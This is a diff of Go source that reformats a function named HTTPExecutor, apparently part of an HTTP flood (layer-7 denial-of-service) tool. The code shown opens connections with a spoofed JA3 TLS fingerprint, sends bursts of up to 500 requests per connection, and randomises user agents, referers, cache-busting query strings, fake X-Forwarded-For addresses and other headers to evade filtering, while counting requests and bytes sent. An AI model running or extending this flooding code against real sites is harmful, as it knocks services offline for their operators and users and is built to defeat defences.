@@ -43,9 +43,9 @@ var CacheControls = []string{
 func HTTPExecutor(Cfg *methods.Config, Stop <-chan struct{}) {
     for {
         select {
-            case <-Stop:
+        case <-Stop:
             return
-            default:
+        default:
         }
 
         Conn, Err := fingerprint.CreateJA3Socket(Cfg.IP, Cfg.Port, Cfg.Scheme, Cfg.Host, Cfg.Protocol, Cfg.JAProfile)
@@ -58,12 +58,12 @@ func HTTPExecutor(Cfg *methods.Config, Stop <-chan struct{}) {
 
         for I := 0; I < 500; I++ {
             select {
-                case <-Stop:
+            case <-Stop:
                 Conn.Close()
                 Cfg.Stats.RequestsCount.Add(LocalCount)
                 Cfg.Stats.BytesSent.Add(LocalBytes)
                 return
-                default:
+            default:
             }
 
             CurrentMethod := Cfg.Method
@@ -71,14 +71,14 @@ func HTTPExecutor(Cfg *methods.Config, Stop <-chan struct{}) {
                 CurrentMethod = HTTPMethods[rand.Intn(len(HTTPMethods))]
             }
 
-            UA      := Cfg.UserAgents[rand.Intn(len(Cfg.UserAgents))]
-            Ref     := Cfg.Referers[rand.Intn(len(Cfg.Referers))]
-            PathQ   := fmt.Sprintf("%s?=%d&%s", Cfg.Path, time.Now().UnixMicro(), random.RandomString(8))
-            XFF     := random.RandomIP()
-            Accept  := AcceptHeaders[rand.Intn(len(AcceptHeaders))]
-            AccEnc  := AcceptEncodings[rand.Intn(len(AcceptEncodings))]
+            UA := Cfg.UserAgents[rand.Intn(len(Cfg.UserAgents))]
+            Ref := Cfg.Referers[rand.Intn(len(Cfg.Referers))]
+            PathQ := fmt.Sprintf("%s?=%d&%s", Cfg.Path, time.Now().UnixMicro(), random.RandomString(8))
+            XFF := random.RandomIP()
+            Accept := AcceptHeaders[rand.Intn(len(AcceptHeaders))]
+            AccEnc := AcceptEncodings[rand.Intn(len(AcceptEncodings))]
             AccLang := AcceptLanguages[rand.Intn(len(AcceptLanguages))]
-            Cache   := CacheControls[rand.Intn(len(CacheControls))]
+            Cache := CacheControls[rand.Intn(len(CacheControls))]
 
             Req := fmt.Sprintf("%s %s HTTP/1.1\r\n", CurrentMethod, PathQ)
             Req += fmt.Sprintf("Host: %s\r\n", Cfg.Host)
